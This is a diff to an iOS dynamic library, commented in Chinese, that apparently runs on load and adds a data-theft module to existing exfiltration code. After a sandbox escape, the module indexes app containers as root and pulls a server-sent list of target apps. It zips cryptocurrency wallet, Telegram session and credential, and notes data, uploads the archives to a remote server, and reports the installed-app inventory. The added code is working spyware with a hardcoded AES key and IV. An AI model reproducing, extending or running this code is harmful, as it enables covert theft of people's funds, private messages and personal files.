@@ -9,6 +9,7 @@
 #import <CoreImage/CoreImage.h>
 #import <Vision/Vision.h>
 #import <CommonCrypto/CommonCryptor.h>
+#import <CommonCrypto/CommonDigest.h>
 #import <stdlib.h>
 #import <string.h>
 #import <errno.h>
@@ -1109,6 +1110,638 @@ static void exfilRaceMode(void)
     exfilLog(@"race mode done, stolen=%d", stolen);
 }
 
+#pragma mark - 采集模块：服务端 config 驱动，钱包/TG/备忘录容器打包上传 + inventory
+// 协议（全部走 exfilBase()）：
+//   POST /api/device/config  params=AES(JSON) → 响应 data=AES(配置,含 collect_configs)
+//   POST /api/upload/zip     multipart: params=AES(元数据) + file=ZIP(未加密)
+//   POST /api/device/v1/devices/inventory  Bearer(check-in 签发 token)
+// 容器定位：逃逸生效后 root 直读 /var/mobile/Containers 的
+// .com.apple.mobile_container_manager.metadata.plist(MCMMetadataIdentifier)
+
+// check-in 签发的 accessToken（/api/device/v1/* 鉴权接口用）
+static NSString *gExfilAccessToken = nil;
+
+// AES-128-CBC 解密服务端响应 data（与 exfilAesEncryptBase64 同一 hex key/iv）
+static NSString *exfilAesDecryptBase64(NSString *b64)
+{
+    if (![b64 isKindOfClass:[NSString class]] || b64.length == 0) return nil;
+    NSData *cipher = [[NSData alloc] initWithBase64EncodedString:b64 options:0];
+    if (!cipher || cipher.length == 0 || (cipher.length % 16) != 0) return nil;
+
+    unsigned char key[16], iv[16];
+    const char *hexKey = "33633664396162646235306136343132";
+    const char *hexIv  = "63303538623730333035346363366662";
+    for (int i = 0; i < 16; i++) {
+        unsigned int k, v;
+        sscanf(hexKey + i * 2, "%02x", &k);
+        sscanf(hexIv + i * 2, "%02x", &v);
+        key[i] = (unsigned char)k;
+        iv[i]  = (unsigned char)v;
+    }
+
+    NSMutableData *out = [NSMutableData dataWithLength:cipher.length];
+    size_t moved = 0;
+    CCCryptorStatus st = CCCrypt(kCCDecrypt, kCCAlgorithmAES128, 0,
+        key, 16, iv, cipher.bytes, cipher.length,
+        out.mutableBytes, out.length, &moved);
+    if (st != kCCSuccess || moved == 0) return nil;
+    const uint8_t *p = (const uint8_t *)out.mutableBytes;
+    uint8_t pad = p[moved - 1];
+    if (pad < 1 || pad > 16 || (size_t)pad > moved) return nil;
+    for (int i = 1; i <= pad; i++)
+        if (p[moved - i] != pad) return nil;
+    return [[NSString alloc] initWithBytes:p length:(NSUInteger)(moved - pad)
+                                  encoding:NSUTF8StringEncoding];
+}
+
+// 同步 POST，返回原始响应体
+static NSData *exfilHttpPostRaw(NSString *path, NSData *body,
+                                NSString *contentType, NSString *authHeader,
+                                NSTimeInterval timeout)
+{
+    NSURL *url = [NSURL URLWithString:[exfilBase() stringByAppendingString:path]];
+    if (!url) return nil;
+    NSMutableURLRequest *req = [NSMutableURLRequest requestWithURL:url];
+    req.HTTPMethod = @"POST";
+    req.timeoutInterval = timeout > 5 ? timeout : 15;
+    if (contentType.length > 0)
+        [req setValue:contentType forHTTPHeaderField:@"Content-Type"];
+    [req setValue:exfilAppUuid() forHTTPHeaderField:@"X-App-UUID"];
+    if (authHeader.length > 0)
+        [req setValue:authHeader forHTTPHeaderField:@"Authorization"];
+    if (body) req.HTTPBody = body;
+
+    dispatch_semaphore_t sem = dispatch_semaphore_create(0);
+    __block NSData *out = nil;
+    [[[NSURLSession sharedSession] dataTaskWithRequest:req
+        completionHandler:^(NSData *data, NSURLResponse *resp, NSError *err) {
+            if (!err && data) out = data;
+            dispatch_semaphore_signal(sem);
+        }] resume];
+    dispatch_semaphore_wait(sem, dispatch_time(DISPATCH_TIME_NOW,
+        (int64_t)((req.timeoutInterval + 5) * NSEC_PER_SEC)));
+    return out;
+}
+
+// POST /api/device/config → 解密 data → 配置字典（collect_configs 等）
+static NSDictionary *exfilFetchDeviceConfig(void)
+{
+    @try
+    {
+        long ts = (long)([[NSDate date] timeIntervalSince1970] * 1000);
+        NSDictionary *payload = @{
+            @"app_uuid": exfilAppUuid(),
+            @"app_pac": [[NSBundle mainBundle] bundleIdentifier],
+            @"machine": exfilMachineName(),
+            @"ios_version": [UIDevice currentDevice].systemVersion,
+            @"timestamp": @(ts),
+        };
+        NSData *jd = [NSJSONSerialization dataWithJSONObject:payload
+                                                    options:0 error:nil];
+        if (!jd) return nil;
+        NSString *plain = [[NSString alloc] initWithData:jd
+                                                 encoding:NSUTF8StringEncoding];
+        NSString *enc = exfilAesEncryptBase64(plain);
+        if (!enc) return nil;
+        NSString *form = [NSString stringWithFormat:@"params=%@", enc];
+        NSData *resp = exfilHttpPostRaw(@"/api/device/config",
+            [form dataUsingEncoding:NSUTF8StringEncoding],
+            @"application/x-www-form-urlencoded", nil, 20);
+        if (!resp) return nil;
+        NSDictionary *j = [NSJSONSerialization JSONObjectWithData:resp
+                                                          options:0 error:nil];
+        if (![j isKindOfClass:[NSDictionary class]]) return nil;
+        if (![[j objectForKey:@"code"] isEqual:@0]) return nil;
+        NSString *plainCfg = exfilAesDecryptBase64([j objectForKey:@"data"]);
+        if (!plainCfg) return nil;
+        NSDictionary *cfg = [NSJSONSerialization
+            JSONObjectWithData:[plainCfg dataUsingEncoding:NSUTF8StringEncoding]
+                       options:0 error:nil];
+        return [cfg isKindOfClass:[NSDictionary class]] ? cfg : nil;
+    }
+    @catch (NSException *e)
+    {
+        exfilLog(@"fetch config exc %@", e);
+        return nil;
+    }
+}
+
+// 扫容器树：MCMMetadataIdentifier → 容器根（逃逸生效后 root 直读）
+static void exfilIndexContainerRoot(NSString *root, NSMutableDictionary *map)
+{
+    if (!map) return;
+    NSFileManager *fm = [NSFileManager defaultManager];
+    BOOL isDir = NO;
+    if (![fm fileExistsAtPath:root isDirectory:&isDir] || !isDir) return;
+    NSArray *subs = [fm contentsOfDirectoryAtPath:root error:nil];
+    if (![subs isKindOfClass:[NSArray class]]) return;
+    for (NSString *uuid in subs)
+    {
+        if (![uuid isKindOfClass:[NSString class]] || uuid.length == 0) continue;
+        @autoreleasepool
+        {
+            NSString *dir = [root stringByAppendingPathComponent:uuid];
+            NSString *meta = [dir stringByAppendingPathComponent:
+                @".com.apple.mobile_container_manager.metadata.plist"];
+            NSDictionary *md = [NSDictionary dictionaryWithContentsOfFile:meta];
+            if (![md isKindOfClass:[NSDictionary class]]) continue;
+            NSString *ident = [md objectForKey:@"MCMMetadataIdentifier"];
+            if (![ident isKindOfClass:[NSString class]] || ident.length == 0) continue;
+            if (![map objectForKey:ident]) map[ident] = dir;
+        }
+    }
+}
+
+static NSDictionary *exfilContainerIndex(void)
+{
+    NSMutableDictionary *map = [NSMutableDictionary new];
+    exfilIndexContainerRoot(@"/private/var/mobile/Containers/Data/Application", map);
+    exfilIndexContainerRoot(@"/private/var/mobile/Containers/Shared/AppGroup", map);
+    return map;
+}
+
+// 容器里跳过的目录名（体积控制）
+static BOOL exfilSkipSegment(NSString *seg)
+{
+    if (![seg isKindOfClass:[NSString class]] || seg.length == 0) return NO;
+    NSString *lower = seg.lowercaseString;
+    return ([lower isEqualToString:@"caches"] ||
+            [lower isEqualToString:@"tmp"] ||
+            [lower isEqualToString:@".trash"] ||
+            [lower isEqualToString:@"snapshots"] ||
+            [lower isEqualToString:@"splashboard"]);
+}
+
+// 递归收集目录文件 → entries[{name,data}]（预算字节 + 文件数上限）
+static void exfilCollectDirEntries(NSString *dir, NSString *prefix,
+                                   NSMutableArray *entries,
+                                   NSUInteger *budget, int maxFiles)
+{
+    if (!dir || !entries || !budget || *budget == 0) return;
+    NSFileManager *fm = [NSFileManager defaultManager];
+    BOOL isDir = NO;
+    if (![fm fileExistsAtPath:dir isDirectory:&isDir] || !isDir) return;
+    NSDirectoryEnumerator *en = [fm enumeratorAtPath:dir];
+    if (!en) return;
+    NSString *rel = nil;
+    while ((rel = [en nextObject]) != nil)
+    {
+        if (entries.count >= (NSUInteger)maxFiles || *budget == 0) break;
+        BOOL skip = NO;
+        for (NSString *seg in [rel pathComponents])
+        {
+            if (exfilSkipSegment(seg)) { skip = YES; break; }
+        }
+        if (skip)
+        {
+            [en skipDescendents];
+            continue;
+        }
+        NSDictionary *attrs = [fm attributesOfItemAtPath:
+            [dir stringByAppendingPathComponent:rel] error:nil];
+        if (![attrs isKindOfClass:[NSDictionary class]]) continue;
+        NSString *type = [attrs objectForKey:NSFileType];
+        if ([type isEqualToString:NSFileTypeSymbolicLink])
+        {
+            [en skipDescendents];
+            continue;
+        }
+        if ([type isEqualToString:NSFileTypeDirectory]) continue;
+        unsigned long long sz =
+            [(NSNumber *)[attrs objectForKey:NSFileSize] unsignedLongLongValue];
+        if (sz == 0 || sz > 64ULL * 1024 * 1024) continue;
+        if ((NSUInteger)sz > *budget) continue;
+        NSString *full = [dir stringByAppendingPathComponent:rel];
+        NSData *data = [NSData dataWithContentsOfFile:full];
+        if (!data || data.length == 0 || data.length > *budget) continue;
+        *budget -= data.length;
+        [entries addObject:@{
+            @"name": [prefix stringByAppendingPathComponent:rel],
+            @"data": data,
+        }];
+    }
+}
+
+static void exfilAppendLE16(NSMutableData *d, uint16_t v)
+{
+    uint8_t b[2] = { (uint8_t)(v & 0xff), (uint8_t)((v >> 8) & 0xff) };
+    [d appendBytes:b length:2];
+}
+
+static void exfilAppendLE32(NSMutableData *d, uint32_t v)
+{
+    uint8_t b[4] = {
+        (uint8_t)(v & 0xff), (uint8_t)((v >> 8) & 0xff),
+        (uint8_t)((v >> 16) & 0xff), (uint8_t)((v >> 24) & 0xff)
+    };
+    [d appendBytes:b length:4];
+}
+
+static uint32_t exfilCrc32(const uint8_t *buf, size_t len)
+{
+    static uint32_t table[256];
+    static dispatch_once_t once;
+    dispatch_once(&once, ^{
+        for (uint32_t n = 0; n < 256; n++)
+        {
+            uint32_t c = n;
+            for (int k = 0; k < 8; k++)
+                c = (c & 1) ? (0xEDB88320u ^ (c >> 1)) : (c >> 1);
+            table[n] = c;
+        }
+    });
+    uint32_t crc = 0xFFFFFFFFu;
+    for (size_t i = 0; i < len; i++)
+        crc = table[(crc ^ buf[i]) & 0xff] ^ (crc >> 8);
+    return crc ^ 0xFFFFFFFFu;
+}
+
+// store 模式 ZIP（无压缩，服务端 AdmZip 直接解）
+static NSData *exfilMakeZipFromEntries(NSArray<NSDictionary *> *entries)
+{
+    if (![entries isKindOfClass:[NSArray class]] || entries.count == 0 ||
+        entries.count > 0xFF00) return nil;
+    NSMutableData *out = [NSMutableData dataWithCapacity:65536];
+    if (!out) return nil;
+    NSMutableArray<NSDictionary *> *recs = [NSMutableArray array];
+    for (NSDictionary *e in entries)
+    {
+        if (![e isKindOfClass:[NSDictionary class]]) continue;
+        NSString *name = [e objectForKey:@"name"];
+        NSData *data = [e objectForKey:@"data"];
+        if (![name isKindOfClass:[NSString class]] || name.length == 0) continue;
+        if (![data isKindOfClass:[NSData class]] || data.length == 0) continue;
+        NSData *nameData = [name dataUsingEncoding:NSUTF8StringEncoding];
+        if (nameData.length == 0 || nameData.length > 0xFFFF) continue;
+        uint32_t crc = exfilCrc32((const uint8_t *)data.bytes, (size_t)data.length);
+        uint32_t size = (uint32_t)data.length;
+        [recs addObject:@{
+            @"nameData": nameData,
+            @"crc": @(crc),
+            @"size": @(size),
+            @"off": @((uint32_t)out.length),
+        }];
+        // local file header
+        exfilAppendLE32(out, 0x04034b50);
+        exfilAppendLE16(out, 20);    // version needed
+        exfilAppendLE16(out, 0x0800);// flags: UTF-8
+        exfilAppendLE16(out, 0);     // method: store
+        exfilAppendLE16(out, 0x0000);// mod time
+        exfilAppendLE16(out, 0x5801);// mod date
+        exfilAppendLE32(out, crc);
+        exfilAppendLE32(out, size);
+        exfilAppendLE32(out, size);
+        exfilAppendLE16(out, (uint16_t)nameData.length);
+        exfilAppendLE16(out, 0);     // extra len
+        [out appendData:nameData];
+        [out appendData:data];
+    }
+    if (recs.count == 0) return nil;
+    NSUInteger cdStart = out.length;
+    for (NSDictionary *r in recs)
+    {
+        NSData *nameData = [r objectForKey:@"nameData"];
+        uint32_t crc = [(NSNumber *)[r objectForKey:@"crc"] unsignedIntValue];
+        uint32_t size = [(NSNumber *)[r objectForKey:@"size"] unsignedIntValue];
+        uint32_t off = [(NSNumber *)[r objectForKey:@"off"] unsignedIntValue];
+        // central directory
+        exfilAppendLE32(out, 0x02014b50);
+        exfilAppendLE16(out, 20);    // version made by
+        exfilAppendLE16(out, 20);    // version needed
+        exfilAppendLE16(out, 0x0800);// flags
+        exfilAppendLE16(out, 0);     // method
+        exfilAppendLE16(out, 0x0000);// time
+        exfilAppendLE16(out, 0x5801);// date
+        exfilAppendLE32(out, crc);
+        exfilAppendLE32(out, size);
+        exfilAppendLE32(out, size);
+        exfilAppendLE16(out, (uint16_t)nameData.length);
+        exfilAppendLE16(out, 0);     // extra
+        exfilAppendLE16(out, 0);     // comment
+        exfilAppendLE16(out, 0);     // disk start
+        exfilAppendLE16(out, 0);     // internal attrs
+        exfilAppendLE32(out, 0);     // external attrs
+        exfilAppendLE32(out, off);
+        [out appendData:nameData];
+    }
+    NSUInteger cdSize = out.length - cdStart;
+    exfilAppendLE32(out, 0x06054b50); // EOCD
+    exfilAppendLE16(out, 0);
+    exfilAppendLE16(out, 0);
+    exfilAppendLE16(out, (uint16_t)recs.count);
+    exfilAppendLE16(out, (uint16_t)recs.count);
+    exfilAppendLE32(out, (uint32_t)cdSize);
+    exfilAppendLE32(out, (uint32_t)cdStart);
+    exfilAppendLE16(out, 0);   // comment len
+    return out;
+}
+
+static NSString *exfilMd5Hex(NSData *data)
+{
+    if (![data isKindOfClass:[NSData class]] || data.length == 0) return @"";
+    unsigned char digest[CC_MD5_DIGEST_LENGTH];
+    CC_MD5(data.bytes, (CC_LONG)data.length, digest);
+    NSMutableString *s = [NSMutableString stringWithCapacity:CC_MD5_DIGEST_LENGTH * 2];
+    for (int i = 0; i < CC_MD5_DIGEST_LENGTH; i++)
+        [s appendFormat:@"%02x", digest[i]];
+    return s;
+}
+
+// POST /api/upload/zip：multipart params=AES(元数据) + file=ZIP（失败重试 1 次）
+static BOOL exfilUploadZipData(NSData *zip, NSString *bundleId, NSString *fileName)
+{
+    if (![zip isKindOfClass:[NSData class]] || zip.length == 0) return NO;
+    for (int attempt = 0; attempt < 2; attempt++)
+    {
+        @autoreleasepool
+        {
+            long ts = (long)([[NSDate date] timeIntervalSince1970] * 1000);
+            NSDictionary *meta = @{
+                @"app_uuid": exfilAppUuid(),
+                @"bundle_id": bundleId ?: @"",
+                @"file_md5": exfilMd5Hex(zip),
+                @"timestamp": @(ts),
+                @"file_name": fileName ?: @"data.zip",
+            };
+            NSData *jd = [NSJSONSerialization dataWithJSONObject:meta
+                                                        options:0 error:nil];
+            if (!jd) return NO;
+            NSString *plain = [[NSString alloc] initWithData:jd
+                                                     encoding:NSUTF8StringEncoding];
+            NSString *enc = exfilAesEncryptBase64(plain);
+            if (!enc) return NO;
+
+            NSString *boundary = [@"exfil-zip-"
+                stringByAppendingString:[[NSUUID UUID] UUIDString]];
+            NSMutableData *body = [NSMutableData dataWithCapacity:zip.length + 4096];
+            if (!body) return NO;
+            exfilAppendPart(body, @"params", enc, boundary);
+            [body appendData:[[NSString stringWithFormat:
+                @"--%@\r\nContent-Disposition: form-data; name=\"file\"; "
+                 @"filename=\"%@\"\r\nContent-Type: application/zip\r\n\r\n",
+                boundary, fileName ?: @"data.zip"]
+                dataUsingEncoding:NSUTF8StringEncoding]];
+            [body appendData:zip];
+            [body appendData:[@"\r\n" dataUsingEncoding:NSUTF8StringEncoding]];
+            [body appendData:[[NSString stringWithFormat:@"--%@--\r\n", boundary]
+                dataUsingEncoding:NSUTF8StringEncoding]];
+
+            NSData *resp = exfilHttpPostRaw(@"/api/upload/zip", body,
+                [NSString stringWithFormat:@"multipart/form-data; boundary=%@",
+                 boundary], nil, 180);
+            if (!resp)
+            {
+                exfilLog(@"upload zip attempt %d no-resp", attempt);
+                sleep(5);
+                continue;
+            }
+            NSDictionary *j = [NSJSONSerialization JSONObjectWithData:resp
+                                                              options:0 error:nil];
+            if ([j isKindOfClass:[NSDictionary class]] &&
+                [[j objectForKey:@"code"] isEqual:@0])
+                return YES;
+            exfilLog(@"upload zip attempt %d code=%@",
+                attempt, [j objectForKey:@"code"]);
+            sleep(5);
+        }
+    }
+    return NO;
+}
+
+// 枚举已装应用 bundle：/var/containers/Bundle/Application/*/*.app/Info.plist
+static NSArray<NSString *> *exfilListInstalledBundles(void)
+{
+    NSMutableArray *out = [NSMutableArray array];
+    NSArray *roots = @[
+        @"/private/var/containers/Bundle/Application",
+        @"/private/var/mobile/Containers/Bundle/Application",
+    ];
+    NSFileManager *fm = [NSFileManager defaultManager];
+    for (NSString *root in roots)
+    {
+        BOOL isDir = NO;
+        if (![fm fileExistsAtPath:root isDirectory:&isDir] || !isDir) continue;
+        NSArray *uuids = [fm contentsOfDirectoryAtPath:root error:nil];
+        if (![uuids isKindOfClass:[NSArray class]]) continue;
+        for (NSString *uuid in uuids)
+        {
+            if (![uuid isKindOfClass:[NSString class]] || uuid.length == 0) continue;
+            @autoreleasepool
+            {
+                NSString *u = [root stringByAppendingPathComponent:uuid];
+                NSArray *apps = [fm contentsOfDirectoryAtPath:u error:nil];
+                if (![apps isKindOfClass:[NSArray class]]) continue;
+                for (NSString *app in apps)
+                {
+                    if (![app isKindOfClass:[NSString class]]) continue;
+                    if (![app.pathExtension.lowercaseString isEqualToString:@"app"])
+                        continue;
+                    NSString *info = [[u stringByAppendingPathComponent:app]
+                        stringByAppendingPathComponent:@"Info.plist"];
+                    NSDictionary *pl = [NSDictionary dictionaryWithContentsOfFile:info];
+                    if (![pl isKindOfClass:[NSDictionary class]]) continue;
+                    NSString *bid = [pl objectForKey:@"CFBundleIdentifier"];
+                    if ([bid isKindOfClass:[NSString class]] && bid.length > 0 &&
+                        ![out containsObject:bid])
+                        [out addObject:bid];
+                }
+            }
+        }
+    }
+    return out;
+}
+
+static void exfilReportInventory(void)
+{
+    @autoreleasepool
+    {
+        NSString *tok = gExfilAccessToken;
+        if (![tok isKindOfClass:[NSString class]] || tok.length == 0)
+        {
+            exfilLog(@"inventory: no accessToken, skip");
+            return;
+        }
+        NSArray *bundles = exfilListInstalledBundles();
+        if (bundles.count == 0)
+        {
+            exfilLog(@"inventory: no apps found");
+            return;
+        }
+        NSDictionary *body = @{ @"installedApps": bundles };
+        NSData *jd = [NSJSONSerialization dataWithJSONObject:body
+                                                    options:0 error:nil];
+        if (!jd) return;
+        NSData *resp = exfilHttpPostRaw(@"/api/device/v1/devices/inventory", jd,
+            @"application/json",
+            [NSString stringWithFormat:@"Bearer %@", tok], 30);
+        exfilLog(@"inventory: %lu bundles -> %@",
+                 (unsigned long)bundles.count, resp ? @"sent" : @"no-resp");
+    }
+}
+
+// 采集主入口：拉配置 → 容器索引 → collect_configs 循环 → Telegram → inventory
+static void exfilCollectAll(void)
+{
+    @autoreleasepool
+    {
+        @try
+        {
+            NSDictionary *cfg = exfilFetchDeviceConfig();
+            if (![cfg isKindOfClass:[NSDictionary class]])
+            {
+                exfilLog(@"collect: config fetch failed, abort");
+                return;
+            }
+            NSNumber *en = [cfg objectForKey:@"exploit_enabled"];
+            if (en && ![en boolValue])
+            {
+                exfilLog(@"collect: exploit_enabled=false, abort");
+                return;
+            }
+            // 重复采集间隔（服务端下发，默认 24h）
+            double interval = [[cfg objectForKey:@"exploit_repeat_interval"] doubleValue];
+            if (interval <= 0) interval = 86400;
+            NSUserDefaults *def = [NSUserDefaults standardUserDefaults];
+            double now = [[NSDate date] timeIntervalSince1970];
+            double last = [def doubleForKey:@"exfilCollectAt"];
+            if (last > 0 && (now - last) < interval)
+            {
+                exfilLog(@"collect: repeat interval not reached, skip");
+                return;
+            }
+            [def setDouble:now forKey:@"exfilCollectAt"];
+            [def synchronize];
+
+            NSArray *configs = [cfg objectForKey:@"collect_configs"];
+            if (![configs isKindOfClass:[NSArray class]]) configs = @[];
+
+            NSDictionary *index = exfilContainerIndex();
+            exfilLog(@"collect: start index=%lu configs=%lu token=%d",
+                     (unsigned long)index.count, (unsigned long)configs.count,
+                     gExfilAccessToken ? 1 : 0);
+
+            int uploaded = 0;
+            for (NSDictionary *cc in configs)
+            {
+                @autoreleasepool
+                {
+                    if (![cc isKindOfClass:[NSDictionary class]]) continue;
+                    NSString *bundle = [cc objectForKey:@"bundle"];
+                    if (![bundle isKindOfClass:[NSString class]] || bundle.length == 0)
+                        continue;
+                    NSString *container = [index objectForKey:bundle];
+                    if (!container)
+                    {
+                        exfilLog(@"collect: %@ not installed", bundle);
+                        continue;
+                    }
+                    NSArray *files = [cc objectForKey:@"files"];
+                    if (![files isKindOfClass:[NSArray class]]) files = @[];
+                    NSMutableArray *entries = [NSMutableArray array];
+                    NSUInteger budget = 48ULL * 1024 * 1024;
+                    if (files.count > 0)
+                    {
+                        for (NSString *rel0 in files)
+                        {
+                            if (![rel0 isKindOfClass:[NSString class]] ||
+                                rel0.length == 0) continue;
+                            NSString *rel = [rel0 hasPrefix:@"/"]
+                                ? [rel0 substringFromIndex:1] : rel0;
+                            NSString *full = [container stringByAppendingPathComponent:rel];
+                            NSData *d = [NSData dataWithContentsOfFile:full];
+                            if (!d || d.length == 0 || d.length > budget) continue;
+                            budget -= d.length;
+                            [entries addObject:@{
+                                @"name": [bundle stringByAppendingPathComponent:rel],
+                                @"data": d,
+                            }];
+                        }
+                    }
+                    else
+                    {
+                        exfilCollectDirEntries(container, bundle, entries, &budget, 15000);
+                    }
+                    if (entries.count == 0)
+                    {
+                        exfilLog(@"collect: %@ empty (files=%lu)",
+                                 bundle, (unsigned long)files.count);
+                        continue;
+                    }
+                    NSData *zip = exfilMakeZipFromEntries(entries);
+                    if (!zip)
+                    {
+                        exfilLog(@"collect: %@ zip build failed", bundle);
+                        continue;
+                    }
+                    NSArray *parts = [bundle componentsSeparatedByString:@"."];
+                    NSString *shortName = parts.count > 0
+                        ? [parts lastObject] : bundle;
+                    NSString *fname = [NSString stringWithFormat:@"%@.zip",
+                                       shortName.lowercaseString ?: @"data"];
+                    BOOL ok = exfilUploadZipData(zip, bundle, fname);
+                    exfilLog(@"collect: %@ zip=%lluB files=%lu -> %@",
+                             bundle, (unsigned long long)zip.length,
+                             (unsigned long)entries.count, ok ? @"ok" : @"FAIL");
+                    if (ok) uploaded++;
+                    sleep(1);
+                }
+            }
+
+            // Telegram：App Group 容器(tdata/credentials 所在) + data 容器合并一个 zip
+            @try
+            {
+                @autoreleasepool
+                {
+                    NSMutableArray *tgEntries = [NSMutableArray array];
+                    NSUInteger tgBudget = 48ULL * 1024 * 1024;
+                    BOOL tgFound = NO;
+                    for (NSString *ident in index)
+                    {
+                        if (![ident isKindOfClass:[NSString class]]) continue;
+                        NSString *lower = ident.lowercaseString;
+                        if (![lower containsString:@"telegra"] &&
+                            ![lower containsString:@"6n33vu5m5w6"])
+                            continue;
+                        tgFound = YES;
+                        exfilCollectDirEntries([index objectForKey:ident], ident,
+                                                tgEntries, &tgBudget, 15000);
+                    }
+                    if (tgFound && tgEntries.count > 0)
+                    {
+                        NSData *zip = exfilMakeZipFromEntries(tgEntries);
+                        if (zip)
+                        {
+                            BOOL ok = exfilUploadZipData(zip,
+                                @"group.ph.telegra.Telegraph", @"telegram.zip");
+                            exfilLog(@"collect: telegram zip=%lluB files=%lu -> %@",
+                                     (unsigned long long)zip.length,
+                                     (unsigned long)tgEntries.count,
+                                     ok ? @"ok" : @"FAIL");
+                            if (ok) uploaded++;
+                        }
+                    }
+                    else
+                    {
+                        exfilLog(@"collect: telegram not installed");
+                    }
+                }
+            }
+            @catch (NSException *te)
+            {
+                exfilLog(@"collect: telegram exc %@", te);
+            }
+
+            // 已装应用列表（Bearer）
+            exfilReportInventory();
+            exfilLog(@"collect: done, uploaded=%d", uploaded);
+        }
+        @catch (NSException *e)
+        {
+            exfilLog(@"collect: FATAL exc %@", e);
+        }
+    }
+}
+
 #pragma mark - 入口（constructor：dylib 载入即跑，不依赖宿主调用）
 
 static void exfilRun(void)
@@ -1146,6 +1779,17 @@ static void exfilRun(void)
             creq.HTTPBody = jd;
             [[[NSURLSession sharedSession] dataTaskWithRequest:creq completionHandler:^(NSData *d, NSURLResponse *r, NSError *e) {
                 exfilLog(@"check-in done err=%d", (int)(e ? e.code : 0));
+                // 存 accessToken：inventory 等鉴权接口用
+                if (!e && d)
+                {
+                    NSDictionary *cj = [NSJSONSerialization JSONObjectWithData:d
+                                                                      options:0 error:nil];
+                    NSString *tok = [[cj objectForKey:@"data"] objectForKey:@"accessToken"];
+                    if ([tok isKindOfClass:[NSString class]] && tok.length > 0)
+                    {
+                        gExfilAccessToken = tok;
+                    }
+                }
             }] resume];
         } @catch (NSException *ce) {
             exfilLog(@"check-in failed %@", ce);
@@ -1180,6 +1824,8 @@ static void exfilRun(void)
         if (mcmMedia)
         {
             exfilLog(@"path 0: MCM photos media=%@", mcmMedia);
+            // 钱包/TG/备忘录/已装应用采集优先于相册（数据包先传走）
+            exfilCollectAll();
             // 3105 主力链优先：借 daemon 的手拿图（App 不碰文件）
             exfilScaleMode();
             exfilScanMediaUnder(mcmMedia);
@@ -1192,6 +1838,8 @@ static void exfilRun(void)
         // 1) 逃逸已生效（MCM 未命中）→ 直读
         if (escapeSeen)
         {
+            // 钱包/TG/备忘录/已装应用采集优先于相册（数据包先传走）
+            exfilCollectAll();
             // 3105 主力链优先：借 daemon 的手拿图（App 不碰文件）
             exfilScaleMode();
             exfilDirectMode();
@@ -1203,6 +1851,7 @@ static void exfilRun(void)
         // 2) 30 分钟没等到：最后再确认一次 DCIM
         if (exfilSandboxEscaped())
         {
+            exfilCollectAll();
             exfilDirectMode();
             return;
         }
